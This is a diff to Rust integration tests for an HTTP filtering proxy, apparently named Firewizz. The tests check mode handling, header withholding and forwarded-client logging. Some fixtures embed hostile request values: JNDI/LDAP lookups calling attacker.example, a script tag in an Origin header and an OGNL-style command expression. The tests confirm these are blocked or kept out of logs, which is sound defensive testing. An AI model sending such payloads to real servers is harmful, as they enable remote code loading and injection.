@@ -1,6 +1,7 @@
 //! Loopback integration tests: no external network or production allow-all policy.
 
 use super::*;
+use crate::forwarding::ClientIdentity;
 use crate::gate::{Operation, PolicyDigest, PolicyRejection, Verdict};
 use http::{HeaderMap, Method};
 use serde_json::{Value, json};
@@ -180,9 +181,20 @@ impl Running {
         mode: Mode,
         limits: Limits,
     ) -> Self {
+        Self::start_trusting(policy, upstream, mode, limits, None).await
+    }
+
+    async fn start_trusting(
+        policy: Arc<dyn RequestPolicy>,
+        upstream: SocketAddr,
+        mode: Mode,
+        limits: Limits,
+        trusted: Option<ClientIdentity>,
+    ) -> Self {
         let capture = Capture::default();
         let upstream = Upstream::parse(&format!("http://{upstream}")).unwrap();
-        let (mut proxy, worker) = Proxy::new(upstream, policy, mode, capture.clone()).unwrap();
+        let (mut proxy, worker) =
+            Proxy::new(upstream, policy, mode, trusted, capture.clone()).unwrap();
         proxy.limits = limits;
         let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
         let address = listener.local_addr().unwrap();
@@ -373,33 +385,96 @@ async fn malformed_framing_is_rejected_by_real_listener() {
 }
 
 #[tokio::test]
-async fn observe_mode_forwards_only_well_formed_body_schema_violations() {
+async fn observe_mode_forwards_every_policy_violation() {
     let backend = Backend::start().await;
     let proxy = Running::start(backend.address, Mode::Observe, Limits::default()).await;
-    let response = exchange(proxy.address, &json_post(r#"{"name":""}"#)).await;
-    assert_status(&response, 200);
-    assert_eq!(backend.accepted(), 1);
-    assert_status(&exchange(proxy.address, &json_post("not-json")).await, 400);
-    assert_status(
-        &exchange(
-            proxy.address,
-            b"GET /unknown HTTP/1.1\r\nHost: public.test\r\n\r\n",
-        )
-        .await,
-        404,
-    );
-    assert_eq!(backend.accepted(), 1);
+    let cases: [(Vec<u8>, &str); 6] = [
+        (json_post(r#"{"name":""}"#), "body_schema_violation"),
+        (json_post("not-json"), "invalid_json"),
+        (
+            b"GET /unknown HTTP/1.1\r\nHost: public.test\r\n\r\n".to_vec(),
+            "unknown_route",
+        ),
+        (
+            b"GET /items/a?extra=1 HTTP/1.1\r\nHost: public.test\r\n\r\n".to_vec(),
+            "invalid_parameter",
+        ),
+        (
+            b"POST /items HTTP/1.1\r\nHost: public.test\r\nContent-Type: text/plain\r\nContent-Length: 2\r\n\r\nhi"
+                .to_vec(),
+            "invalid_media_type",
+        ),
+        (
+            b"GET /items/a HTTP/1.1\r\nHost: public.test\r\nContent-Length: 2\r\n\r\n{}".to_vec(),
+            "invalid_parameter",
+        ),
+    ];
+    for (count, (request, _)) in cases.iter().enumerate() {
+        let response = exchange(proxy.address, request).await;
+        assert_status(&response, 200);
+        assert!(String::from_utf8_lossy(&response).ends_with("backend response"));
+        assert_eq!(backend.accepted(), count + 1);
+    }
+    {
+        // Forwarded unchanged: the backend sees what it would without Firewizz.
+        let requests = backend.requests.lock().unwrap();
+        assert_eq!(requests[1].body.as_ref(), b"not-json");
+        assert_eq!(requests[2].target, "/unknown");
+        assert_eq!(requests[5].body.as_ref(), b"{}");
+    }
     let events = proxy.stop().await;
     assert!(events.iter().all(|e| e["mode"] == "observe"));
-    assert!(
-        events
-            .iter()
-            .any(|e| { e["decision"] == "would_block" && e["reason"] == "body_schema_violation" })
+    let observed: Vec<_> = events
+        .iter()
+        .filter(|e| e["kind"] == "request")
+        .map(|e| {
+            (
+                e["decision"].clone(),
+                e["reason"].clone(),
+                e["status"].clone(),
+            )
+        })
+        .collect();
+    assert_eq!(
+        observed,
+        cases.map(|(_, reason)| (json!("would_block"), json!(reason), json!(200)))
     );
+    // Raw paths and query values never reach the event stream.
+    let text = events.iter().map(Value::to_string).collect::<String>();
+    assert!(!text.contains("/unknown") && !text.contains("extra"));
+}
+
+#[tokio::test]
+async fn observe_mode_still_blocks_transport_violations() {
+    let backend = Backend::start().await;
+    let proxy = Running::start(backend.address, Mode::Observe, Limits::default()).await;
+    let cases: &[(&[u8], u16)] = &[
+        (b"TRACE /items/a HTTP/1.1\r\nHost: public.test\r\n\r\n", 400),
+        (b"GET /items/a HTTP/1.1\r\n\r\n", 400),
+        (
+            b"GET http://public.test/items/a HTTP/1.1\r\nHost: public.test\r\n\r\n",
+            400,
+        ),
+        (b"GET /items/%2F HTTP/1.1\r\nHost: public.test\r\n\r\n", 400),
+        (
+            b"GET /items/a HTTP/1.1\r\nHost: public.test\r\nContent-Encoding: gzip\r\n\r\n",
+            415,
+        ),
+        (
+            b"GET /items/a HTTP/1.1\r\nHost: public.test\r\nContent-Length: 0\r\nContent-Length: 1\r\n\r\n",
+            400,
+        ),
+    ];
+    for (request, status) in cases {
+        assert_status(&exchange(proxy.address, request).await, *status);
+    }
+    assert_eq!(backend.accepted(), 0);
+    let events = proxy.stop().await;
     assert!(
         events
             .iter()
-            .any(|e| { e["decision"] == "block" && e["reason"] == "invalid_json" })
+            .filter(|e| e["kind"] == "request")
+            .all(|e| e["decision"] == "block")
     );
 }
 
@@ -642,7 +717,7 @@ async fn compiled_policy_forwards_only_conforming_requests() {
 }
 
 #[tokio::test]
-async fn compiled_policy_observe_mode_forwards_only_schema_violations() {
+async fn compiled_policy_observe_mode_forwards_every_policy_violation() {
     let backend = Backend::start().await;
     let proxy = Running::start_with(
         compiled_example(),
@@ -651,26 +726,60 @@ async fn compiled_policy_observe_mode_forwards_only_schema_violations() {
         Limits::default(),
     )
     .await;
-    let observed = exchange(proxy.address, &item_post(r#"{"name":"pen","quantity":0}"#)).await;
-    assert_status(&observed, 200);
-    assert_eq!(backend.accepted(), 1);
-    for request in [
-        item_post(r#"{"name":"a","name":"b","quantity":1}"#),
-        item_post("{"),
-        b"GET /api/items/7 HTTP/1.1\r\nHost: public.test\r\n\r\n".to_vec(),
-    ] {
-        assert_status(&exchange(proxy.address, &request).await, 400);
+    let cases = [
+        (
+            item_post(r#"{"name":"pen","quantity":0}"#),
+            "/api/items",
+            "body_schema_violation",
+        ),
+        (
+            item_post(r#"{"name":"a","name":"b","quantity":1}"#),
+            "/api/items",
+            "invalid_json",
+        ),
+        (item_post("{"), "/api/items", "invalid_json"),
+        (
+            b"GET /api/items/7 HTTP/1.1\r\nHost: public.test\r\n\r\n".to_vec(),
+            "/api/items/{id}",
+            "invalid_parameter",
+        ),
+        (
+            b"PUT /api/items/7 HTTP/1.1\r\nHost: public.test\r\n\r\n".to_vec(),
+            "unmatched",
+            "method_not_allowed",
+        ),
+        (
+            b"GET /items/7 HTTP/1.1\r\nHost: public.test\r\n\r\n".to_vec(),
+            "unmatched",
+            "unknown_route",
+        ),
+        // The first integration's token refresh: `{}` to an operation without a body.
+        (
+            b"DELETE /api/items/7 HTTP/1.1\r\nHost: public.test\r\nContent-Type: application/json\r\nContent-Length: 2\r\n\r\n{}"
+                .to_vec(),
+            "/api/items/{id}",
+            "invalid_request",
+        ),
+    ];
+    for (request, _, _) in &cases {
+        assert_status(&exchange(proxy.address, request).await, 200);
     }
     let events = proxy.stop().await;
-    assert_eq!(backend.accepted(), 1);
-    let decisions: Vec<_> = events
+    assert_eq!(backend.accepted(), cases.len());
+    let observed: Vec<_> = events
         .iter()
         .filter(|e| e["kind"] == "request")
-        .map(|e| e["decision"].clone())
+        .map(|e| {
+            (
+                e["decision"].clone(),
+                e["operation"].clone(),
+                e["reason"].clone(),
+            )
+        })
         .collect();
     assert_eq!(
-        decisions,
-        ["would_block", "block", "block", "block"].map(|d| json!(d))
+        observed,
+        cases.map(|(_, operation, reason)| (json!("would_block"), json!(operation), json!(reason)))
     );
 }
 
@@ -693,8 +802,31 @@ async fn compiled_policy_accepts_requests_relayed_by_a_reverse_proxy() {
     assert_eq!(request["reason"], "allowed");
 }
 
+/// A Chromium fetch() POST from a same-origin SPA, relayed by Caddy (#24).
+fn browser_post() -> String {
+    let body = r#"{"name":"a","quantity":1}"#;
+    format!(
+        "POST /api/items HTTP/1.1\r\nHost: app.example\r\nContent-Type: application/json\r\nContent-Length: {}\r\nAccept: application/json, text/plain, */*\r\nAccept-Encoding: gzip, deflate, br, zstd\r\nAccept-Language: de-DE,de;q=0.9,en;q=0.8\r\nAuthorization: Bearer token\r\nOrigin: https://app.example\r\nReferer: https://app.example/plan?week=51\r\nPriority: u=1, i\r\nSec-Ch-Ua: \"Chromium\";v=\"131\", \"Not_A Brand\";v=\"24\"\r\nSec-Ch-Ua-Mobile: ?0\r\nSec-Ch-Ua-Platform: \"Windows\"\r\nSec-Fetch-Dest: empty\r\nSec-Fetch-Mode: cors\r\nSec-Fetch-Site: same-origin\r\nUser-Agent: Mozilla/5.0 ${{jndi:ldap://attacker.example/a}}\r\nVia: 1.1 Caddy\r\nX-Forwarded-For: 192.0.2.1\r\n\r\n{body}",
+        body.len()
+    )
+}
+
+/// In BROWSER_METADATA order, which is the order events report them in.
+const BROWSER_METADATA_SENT: [&str; 10] = [
+    "user-agent",
+    "accept-language",
+    "referer",
+    "priority",
+    "sec-fetch-site",
+    "sec-fetch-mode",
+    "sec-fetch-dest",
+    "sec-ch-ua",
+    "sec-ch-ua-mobile",
+    "sec-ch-ua-platform",
+];
+
 #[tokio::test]
-async fn compiled_policy_accepts_browser_requests_and_passes_their_metadata() {
+async fn enforce_admits_browser_requests_but_withholds_their_metadata() {
     let backend = Backend::start().await;
     let proxy = Running::start_with(
         compiled_example(),
@@ -703,28 +835,112 @@ async fn compiled_policy_accepts_browser_requests_and_passes_their_metadata() {
         Limits::default(),
     )
     .await;
-    // A Chromium fetch() POST from a same-origin SPA, relayed by Caddy (#24).
-    let body = r#"{"name":"a","quantity":1}"#;
-    let browser = format!(
-        "POST /api/items HTTP/1.1\r\nHost: app.example\r\nContent-Type: application/json\r\nContent-Length: {}\r\nAccept: application/json, text/plain, */*\r\nAccept-Encoding: gzip, deflate, br, zstd\r\nAccept-Language: de-DE,de;q=0.9,en;q=0.8\r\nAuthorization: Bearer token\r\nOrigin: https://app.example\r\nReferer: https://app.example/plan?week=51\r\nPriority: u=1, i\r\nSec-Ch-Ua: \"Chromium\";v=\"131\", \"Not_A Brand\";v=\"24\"\r\nSec-Ch-Ua-Mobile: ?0\r\nSec-Ch-Ua-Platform: \"Windows\"\r\nSec-Fetch-Dest: empty\r\nSec-Fetch-Mode: cors\r\nSec-Fetch-Site: same-origin\r\nUser-Agent: Mozilla/5.0\r\nVia: 1.1 Caddy\r\nX-Forwarded-For: 192.0.2.1\r\n\r\n{body}",
-        body.len()
+    assert_status(
+        &exchange(proxy.address, browser_post().as_bytes()).await,
+        200,
     );
-    assert_status(&exchange(proxy.address, browser.as_bytes()).await, 200);
     {
         let requests = backend.requests.lock().unwrap();
         let seen = &requests[0].headers;
+        // Kept: authentication, CORS and content negotiation.
         assert_eq!(seen["origin"], "https://app.example");
-        assert_eq!(seen["referer"], "https://app.example/plan?week=51");
-        assert_eq!(seen["sec-fetch-site"], "same-origin");
+        assert_eq!(seen["authorization"], "Bearer token");
+        assert_eq!(seen["accept-encoding"], "gzip, deflate, br, zstd");
+        // Withheld: unvalidated client metadata, including a hostile User-Agent.
+        for name in BROWSER_METADATA_SENT {
+            assert!(!seen.contains_key(name), "{name} reached the backend");
+        }
         assert!(!seen.contains_key("x-forwarded-for"));
     }
     let undeclared = b"GET /api/health HTTP/1.1\r\nHost: app.example\r\nX-Requested-With: XMLHttpRequest\r\n\r\n";
     assert_status(&exchange(proxy.address, undeclared).await, 400);
     let events = proxy.stop().await;
     assert_eq!(backend.accepted(), 1);
+    let request = events.iter().find(|e| e["kind"] == "request").unwrap();
+    assert_eq!(request["decision"], "allow");
+    assert_eq!(request["metadata_headers"], json!(BROWSER_METADATA_SENT));
+    let blocked = events
+        .iter()
+        .filter(|e| e["kind"] == "request")
+        .nth(1)
+        .unwrap();
+    assert!(blocked.get("metadata_headers").is_none());
     let serialized = serde_json::to_string(&events).unwrap();
-    for secret in ["week=51", "de-DE", "Bearer"] {
+    for secret in ["week=51", "de-DE", "Bearer", "jndi", "Mozilla"] {
         assert!(!serialized.contains(secret), "{secret}");
+    }
+}
+
+#[tokio::test]
+async fn observe_forwards_browser_metadata_unchanged_and_reports_it() {
+    let backend = Backend::start().await;
+    let proxy = Running::start_with(
+        compiled_example(),
+        backend.address,
+        Mode::Observe,
+        Limits::default(),
+    )
+    .await;
+    assert_status(
+        &exchange(proxy.address, browser_post().as_bytes()).await,
+        200,
+    );
+    {
+        let requests = backend.requests.lock().unwrap();
+        let seen = &requests[0].headers;
+        assert_eq!(seen["referer"], "https://app.example/plan?week=51");
+        assert_eq!(seen["sec-fetch-site"], "same-origin");
+        assert_eq!(seen["accept-language"], "de-DE,de;q=0.9,en;q=0.8");
+    }
+    let events = proxy.stop().await;
+    let request = events.iter().find(|e| e["kind"] == "request").unwrap();
+    assert_eq!(request["decision"], "allow");
+    assert_eq!(request["metadata_headers"], json!(BROWSER_METADATA_SENT));
+    let serialized = serde_json::to_string(&events).unwrap();
+    for secret in ["week=51", "de-DE", "jndi", "Mozilla"] {
+        assert!(!serialized.contains(secret), "{secret}");
+    }
+}
+
+#[tokio::test]
+async fn malformed_infrastructure_headers_are_denied_as_invalid_header() {
+    let hostile: [&[u8]; 3] = [
+        b"GET /api/health HTTP/1.1\r\nHost: app.example\r\nAuthorization: Bearer ${jndi:ldap://attacker.example/a}\r\n\r\n",
+        b"GET /api/health HTTP/1.1\r\nHost: app.example\r\nOrigin: https://app.example/<script>\r\n\r\n",
+        b"GET /api/health HTTP/1.1\r\nHost: app.example\r\nAccept: %{(#cmd='id')}\r\n\r\n",
+    ];
+    for mode in [Mode::Enforce, Mode::Observe] {
+        let backend = Backend::start().await;
+        let proxy =
+            Running::start_with(compiled_example(), backend.address, mode, Limits::default()).await;
+        for request in hostile {
+            let status = if mode == Mode::Enforce { 400 } else { 200 };
+            assert_status(&exchange(proxy.address, request).await, status);
+        }
+        let events = proxy.stop().await;
+        let requests: Vec<_> = events.iter().filter(|e| e["kind"] == "request").collect();
+        assert_eq!(requests.len(), hostile.len());
+        for event in requests {
+            assert_eq!(event["reason"], "invalid_header");
+            assert_eq!(event["operation"], "/api/health");
+            let decision = if mode == Mode::Enforce {
+                "block"
+            } else {
+                "would_block"
+            };
+            assert_eq!(event["decision"], decision);
+        }
+        // Enforce opens no upstream connection; observe forwards unchanged.
+        let forwarded = if mode == Mode::Enforce {
+            0
+        } else {
+            hostile.len()
+        };
+        assert_eq!(backend.accepted(), forwarded);
+        let serialized = serde_json::to_string(&events).unwrap();
+        for value in ["jndi", "script", "cmd"] {
+            assert!(!serialized.contains(value), "{value}");
+        }
     }
 }
 
@@ -1013,4 +1229,143 @@ async fn shutdown_during_a_reload_compile_is_not_delayed_by_it() {
     drop(release);
     assert!(events.iter().all(|e| e["kind"] != "policy_reloaded"));
     assert_eq!(events.last().unwrap()["kind"], "dropped_events");
+}
+
+/// Forwarding metadata a client could try to inject, plus the contract headers.
+const RELAYED_ITEM: &[u8] = b"GET /api/items/7 HTTP/1.1\r\nHost: public.test\r\nX-Tenant: alpha\r\nX-Forwarded-For: 203.0.113.9\r\nX-Forwarded-Proto: https\r\nX-Forwarded-Host: Public.Test\r\nX-Forwarded-Port: 443\r\nForwarded: for=198.51.100.1\r\nX-Real-IP: 198.51.100.1\r\nVia: 1.1 Caddy\r\n\r\n";
+
+fn forwarding_seen(backend: &Backend) -> Vec<(String, String)> {
+    let requests = backend.requests.lock().unwrap();
+    let mut seen: Vec<_> = requests[0]
+        .headers
+        .iter()
+        .filter(|(name, _)| {
+            matches!(name.as_str(), "forwarded" | "via" | "x-real-ip")
+                || name.as_str().starts_with("x-forwarded-")
+        })
+        .map(|(name, value)| (name.to_string(), value.to_str().unwrap().to_owned()))
+        .collect();
+    seen.sort();
+    seen
+}
+
+fn request_clients(events: &[Value]) -> Vec<Value> {
+    events
+        .iter()
+        .filter(|e| e["kind"] == "request")
+        .map(|e| e.get("client").cloned().unwrap_or(Value::Null))
+        .collect()
+}
+
+#[tokio::test]
+async fn by_default_forwarding_headers_are_removed_and_no_client_is_logged() {
+    let backend = Backend::start().await;
+    let proxy = Running::start_with(
+        compiled_example(),
+        backend.address,
+        Mode::Enforce,
+        Limits::default(),
+    )
+    .await;
+    assert_status(&exchange(proxy.address, RELAYED_ITEM).await, 200);
+    assert!(forwarding_seen(&backend).is_empty());
+    let events = proxy.stop().await;
+    assert_eq!(request_clients(&events), [Value::Null]);
+    let text = serde_json::to_string(&events).unwrap();
+    assert!(!text.contains("203.0.113") && !text.contains("198.51.100"));
+}
+
+#[tokio::test]
+async fn trusted_proxy_headers_are_forwarded_normalized_with_a_full_client() {
+    let backend = Backend::start().await;
+    let proxy = Running::start_trusting(
+        compiled_example(),
+        backend.address,
+        Mode::Enforce,
+        Limits::default(),
+        Some(ClientIdentity::Full),
+    )
+    .await;
+    // The policy accepts the contract headers without declaring them.
+    assert_status(&exchange(proxy.address, RELAYED_ITEM).await, 200);
+    assert_eq!(
+        forwarding_seen(&backend),
+        [
+            ("x-forwarded-for", "203.0.113.9"),
+            ("x-forwarded-host", "public.test"),
+            ("x-forwarded-proto", "https"),
+        ]
+        .map(|(name, value)| (name.to_owned(), value.to_owned()))
+    );
+    let events = proxy.stop().await;
+    assert_eq!(request_clients(&events), [json!("203.0.113.9")]);
+    let text = serde_json::to_string(&events).unwrap();
+    assert!(!text.contains("198.51.100"), "only the proxy's address");
+}
+
+#[tokio::test]
+async fn truncated_client_identifier_is_logged_for_allowed_and_denied_requests() {
+    let backend = Backend::start().await;
+    let proxy = Running::start_trusting(
+        compiled_example(),
+        backend.address,
+        Mode::Enforce,
+        Limits::default(),
+        Some(ClientIdentity::Truncated),
+    )
+    .await;
+    assert_status(&exchange(proxy.address, RELAYED_ITEM).await, 200);
+    let denied =
+        b"GET /admin HTTP/1.1\r\nHost: public.test\r\nX-Forwarded-For: 2001:db8:abcd:12::7\r\n\r\n";
+    assert_status(&exchange(proxy.address, denied).await, 404);
+    assert_eq!(backend.accepted(), 1);
+    // The backend still receives the full address.
+    assert_eq!(forwarding_seen(&backend)[0].1, "203.0.113.9");
+    let events = proxy.stop().await;
+    assert_eq!(
+        request_clients(&events),
+        [json!("203.0.113.0"), json!("2001:db8:abcd::")]
+    );
+    let text = serde_json::to_string(&events).unwrap();
+    assert!(!text.contains("203.0.113.9") && !text.contains("2001:db8:abcd:12"));
+}
+
+#[tokio::test]
+async fn malformed_trusted_forwarding_is_denied_before_upstream_use() {
+    let backend = Backend::start().await;
+    let proxy = Running::start_trusting(
+        compiled_example(),
+        backend.address,
+        Mode::Observe,
+        Limits::default(),
+        Some(ClientIdentity::Full),
+    )
+    .await;
+    // Blocks even in observe mode: a transport check, not a policy decision.
+    for header in [
+        "X-Forwarded-For: 203.0.113.9:51234",
+        "X-Forwarded-For: 203.0.113.9\r\nX-Forwarded-For: 198.51.100.1",
+        "X-Forwarded-Proto: wss",
+        "X-Forwarded-Host: user@public.test",
+    ] {
+        let request = format!(
+            "GET /api/items/7 HTTP/1.1\r\nHost: public.test\r\nX-Tenant: alpha\r\n{header}\r\n\r\n"
+        );
+        assert_status(&exchange(proxy.address, request.as_bytes()).await, 400);
+    }
+    assert_eq!(backend.accepted(), 0);
+    let events = proxy.stop().await;
+    let reasons: Vec<_> = events
+        .iter()
+        .filter(|e| e["kind"] == "request")
+        .map(|e| (e["reason"].clone(), e["decision"].clone()))
+        .collect();
+    assert_eq!(
+        reasons,
+        vec![(json!("invalid_forwarding"), json!("block")); 4]
+    );
+    // Invalid values never become client identifiers or event text.
+    assert_eq!(request_clients(&events), vec![Value::Null; 4]);
+    let text = serde_json::to_string(&events).unwrap();
+    assert!(!text.contains("203.0.113.9") && !text.contains("public.test"));
 }
